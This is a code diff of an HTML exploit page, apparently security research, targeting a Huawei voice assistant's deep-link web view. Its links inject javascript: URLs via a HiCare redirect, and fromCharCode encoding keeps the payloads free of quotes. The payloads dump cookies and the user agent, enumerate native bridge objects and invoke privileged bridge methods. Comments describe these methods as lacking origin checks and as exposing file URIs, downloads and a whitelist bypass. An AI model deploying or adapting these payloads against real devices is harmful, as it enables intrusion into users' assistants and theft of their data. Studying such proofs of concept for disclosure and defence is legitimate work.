@@ -15,30 +15,37 @@
 </head>
 <body>
 
-<h3>链接</h3>
+<h3>A 门禁与白名单</h3>
 <a href="vassistant://voice/main?text=打卡">P1</a>
 <a href="vassistant://voice/main?page=CustomWebPage&url=https://www.baidu.com">P2</a>
 <a href="vassistant://voice/main?page=CustomWebPage&launchFrom=deepResearch&url=javascript:document.write(111)">P3</a>
 <a href="vassistant://voice/main?page=CustomWebPage&launchFrom=deepResearch&url=https://www.baidu.com">P4</a>
 <a href="vassistant://voice/main?page=ExternalWebPage&url=https://www.baidu.com">P5</a>
 <a href="vassistant://voice/main?page=CustomWebPage&launchFrom=deepResearch&url=https://h5hosting-drcn.dbankcdn.cn/sandbox/cch5/huaweipay/marketActions_mar25_hwcOpen/index.html">P6</a>
+
+<h3>B XSS 基线与探测</h3>
 <a href="vassistant://voice/main?page=CustomWebPage&launchFrom=deepResearch&url=https%3A%2F%2Fh5hosting-drcn.dbankcdn.cn%2Fcch5%2FHiCare%2Fbusiness-deepLink%2FdeepLink%2Findex.html%3Ftype%3DopenH5Page%26url%3Djavascript%3Adocument.write(111)">P7</a>
 <a id="p8" href="#">P8</a>
 <a id="p9" href="#">P9</a>
-<a id="p10" href="#">P10</a>
 <a id="p11" href="#">P11</a>
 <a id="p12" href="#">P12</a>
-<a id="p13" href="#">P13</a>
 <a id="p14" href="#">P14</a>
-<a id="p15" href="#">P15</a>
-<a id="p20" href="#">P20</a>
-<a id="p21" href="#">P21</a>
-<a id="p22" href="#">P22</a>
-<a id="p23" href="#">P23</a>
-<a id="p24" href="#">P24</a>
-<a id="p25" href="#">P25</a>
 
-<h3>按钮</h3>
+<h3>C 桥对象枚举</h3>
+<a id="p30" href="#">P30</a>
+<a id="p31" href="#">P31</a>
+
+<h3>D 无来源校验方法调用</h3>
+<a id="p32" href="#">P32</a>
+<a id="p33" href="#">P33</a>
+<a id="p34" href="#">P34</a>
+<a id="p35" href="#">P35</a>
+<a id="p36" href="#">P36</a>
+<a id="p37" href="#">P37</a>
+<a id="p38" href="#">P38</a>
+<a id="p39" href="#">P39</a>
+
+<h3>E 按钮</h3>
 <button id="b1">Q1</button>
 <button id="b2">Q2</button>
 <button id="b3">Q3</button>
@@ -50,59 +57,45 @@ var H5 = 'https://h5hosting-drcn.dbankcdn.cn/cch5/HiCare/business-deepLink/deepL
 function h5(js) { return H5 + '?type=openH5Page&url=' + js; }
 function dl(u) { return 'vassistant://voice/main?page=CustomWebPage&launchFrom=deepResearch&url=' + encodeURIComponent(u); }
 function chr() { return 'String.fromCharCode(' + Array.prototype.slice.call(arguments).join(',') + ')'; }
-// 可读字符串 → String.fromCharCode(...)（payload 内不出现引号）
-function codes(s) {
-  return 'String.fromCharCode(' + s.split('').map(function (c) { return c.charCodeAt(0); }).join(',') + ')';
-}
+function codes(s) { return 'String.fromCharCode(' + s.split('').map(function (c) { return c.charCodeAt(0); }).join(',') + ')'; }
+
+// 带小艺上下文守卫的探测（window.HiSearchNative 仅存在于小艺 CustomWebPage）
+function probe(expr) { return 'javascript:document.write(window.HiSearchNative?' + expr + ':0)'; }
 
 var BROWSER = 'com.huawei.hmos.browser';
-var SELF = 'com.huawei.hmos.vassistant';
+var BAIDU = 'https://www.baidu.com';
 
 var P = {
-  // P8 标记
-  p8: 'javascript:document.write(' + codes('<h1>CLOUDXLAB</h1>') + ')',
+  // B 组
+  p8:  'javascript:document.write(' + codes('<h1>CLOUDXLAB</h1>') + ')',
+  p9:  'javascript:document.write(document.cookie+' + chr(10,45,45,45,10) + '+navigator.userAgent);'
+     + 'console.log(document.cookie);console.log(navigator.userAgent)',
+  p11: probe('Object.getOwnPropertyNames(window.HiSearchNative).join(1)'),
+  p12: probe('window.HiSearchNative.checkAppInstalled(' + codes(BROWSER) + ')'),
+  p14: 'javascript:document.write(111);window.HiSearchNative.splitScreenAndJump(' + codes('superlink://vassistant?h5=' + BAIDU + '&hostWhiteNameList=www.baidu.com') + ')',
 
-  // P9 cookie + UA
-  p9: 'javascript:'
-    + 'document.write(document.cookie+' + chr(10,45,45,45,10) + '+navigator.userAgent);'
-    + 'console.log(document.cookie);'
-    + 'console.log(navigator.userAgent)',
+  // C 组 桥枚举
+  p30: probe('Object.getOwnPropertyNames(window._localWebNative).join(1)'),
+  p31: probe('Object.getOwnPropertyNames(window._localWebNativeFile).join(1)'),
 
-  // P10 对象类型的 window 属性
-  p10: 'javascript:'
-    + 'document.write(Object.getOwnPropertyNames(window).filter(function(n){return typeof window[n]==typeof window}).join(1))',
-
-  // P11 HiSearchNative 实际可调用方法
-  p11: 'javascript:document.write(Object.getOwnPropertyNames(window.HiSearchNative).join(1))',
-
-  // P12 真实包名 → 校验通过则返回 true（WebPage.ets:610 日志在校验之后）
-  p12: 'javascript:document.write(window.HiSearchNative.checkAppInstalled(' + codes(BROWSER) + '))',
-
-  // P13 以小艺身份拉起已安装应用的 deeplink
-  p13: 'javascript:'
-    + 'document.write(111);'
-    + 'window.HiSearchNative.openAppWithDeepLink(' + codes('https://www.baidu.com') + ',' + codes(BROWSER) + ')',
-
-  // P14 splitScreenAndJump → superlink 跳转
-  p14: 'javascript:'
-    + 'document.write(111);'
-    + 'window.HiSearchNative.splitScreenAndJump('
-    + codes('superlink://vassistant?h5=https://www.baidu.com&hostWhiteNameList=www.baidu.com') + ')',
-
-  // P15 带引号对照
-  p15: "javascript:document.write('<h1>CLOUDXLAB_QUOTE</h1>')"
+  // D 组 无来源校验方法
+  // P32 openH5UrlByHwBrowser —— 最高危：superLink 完全由 H5 控制，潜在 URL 白名单绕过
+  p32: 'javascript:document.write(111);window._localWebNative.openH5UrlByHwBrowser(' + codes(BAIDU) + ')',
+  // P33 判别是否可调用（原生桥显示 [native code]）
+  p33: probe('String(window._localWebNative.openH5UrlByHwBrowser)'),
+  // P34 getFileInfo —— 无来源校验，可获取用户文件 originalUri
+  p34: probe('String(window._localWebNativeFile.getFileInfo)'),
+  // P35 download —— 无来源校验
+  p35: probe('String(window._localWebNative.download)'),
+  // P36 shareReport —— 无来源校验
+  p36: probe('String(window._localWebNative.shareReport)'),
+  // P37 closeOption —— 无来源校验（UI 控制）
+  p37: 'javascript:document.write(111);window._localWebNative.closeOption();document.write(222)',
+  // P38 onRegenerateResearchFiles —— 无来源校验
+  p38: 'javascript:document.write(111);window._localWebNative.onRegenerateResearchFiles(location.href);document.write(222)',
+  // P39 getDeepResearchAttach —— 无来源校验
+  p39: probe('String(window._localWebNative.getDeepResearchAttach())')
 };
-
-// P20-P25 桥枚举（带小艺上下文守卫：无引号/无&/无方括号/无花括号）
-function probe(obj) {
-  return 'javascript:document.write(window.HiSearchNative?Object.getOwnPropertyNames(' + obj + ').join(1):0)';
-}
-P.p20 = probe('window.clientJsBridge');
-P.p21 = probe('window._XL_Transcode_API_Bridge_');
-P.p22 = probe('window.XL_Transcode_API');
-P.p23 = probe('window._hwbrNative');
-P.p24 = probe('window._hasdk');
-P.p25 = probe('window.arkMessager');
 
 Object.keys(P).forEach(function (k) {
   var el = document.getElementById(k);
